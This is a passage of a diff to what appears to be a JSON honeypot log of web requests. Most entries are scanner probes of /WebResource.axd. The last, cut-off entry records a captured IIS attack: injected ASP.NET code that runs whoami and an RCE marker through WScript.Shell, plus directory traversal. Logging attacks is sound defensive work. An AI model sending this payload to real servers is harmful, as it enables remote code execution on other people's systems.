+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "167.94.146.48",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-12T09:42:24.883388+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.172.131",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-12T10:42:16.490364+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.186.172",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-12T11:43:27.596898+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.186.175",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-12T12:50:01.630712+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.195.116",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-12T13:46:56.986894+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.195.75",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-12T14:44:37.355677+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.172.201",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-12T16:44:41.931141+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.195.77",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-12T17:45:20.603943+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.172.135",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T00:53:41.778697+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.159.91",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T02:48:45.648951+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.172.100",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T03:44:40.212505+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.159.112",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T04:46:11.680411+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.159.133",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T04:47:44.131349+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.195.117",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T06:55:28.629674+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.186.178",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T14:44:13.786353+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.195.61",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T15:43:16.545760+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.195.245",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T16:48:22.688635+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.172.176",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T17:46:34.269478+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.195.178",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T18:10:29.634969+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.224.92",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T18:50:49.567492+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "167.94.146.55",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T18:54:51.003062+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.172.210",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T19:45:11.452042+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.172.196",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T20:42:50.568924+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.186.202",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T21:42:47.414157+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.172.222",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T22:42:32.873060+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.224.235",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-13T23:42:44.962700+00:00"
   },
   {
     "attempts": 4,
@@ -1031,6 +2821,608 @@
       ".aspx"
     ],
     "ts": "2026-12-13T23:46:28.165827+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.172.44",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-14T02:43:22.251074+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.195.85",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-14T03:42:28.728291+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.159.156",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-14T04:42:48.925151+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.172.181",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-14T05:42:13.438925+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.195.90",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-14T07:46:52.171475+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.195.165",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-14T07:47:22.668776+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.224.79",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-14T15:52:31.199879+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.172.186",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-14T16:44:53.730063+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.224.231",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-14T17:43:31.681943+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "167.94.146.49",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-14T19:44:05.929690+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.195.46",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-14T20:49:18.849855+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.195.111",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-14T21:42:43.828070+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.195.193",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-15T15:50:13.952962+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.159.116",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-15T16:44:41.628761+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.224.227",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-15T17:44:30.232474+00:00"
+  },
+  {
+    "attempts": 4,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/:\u201d,1) #If P=0 End Sub Shared Sub New Dim r=HttpContext.Current.Response r.Write(CreateObject(\u201cWScript.Shell\u201d).Exec(\u201ccmd +\u201d&Chr(47)&\u201cc+whoami&echo+RCE:&set+\"&Chr(47)&\u201ca+96867718-1\u201d).StdOut.ReadAll()) r.End End Sub Sub R(__ctrl) #Const P=1 #EndIf '../../../../../../../../../../../../../../../../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx/?..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "User-Agent": "-"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
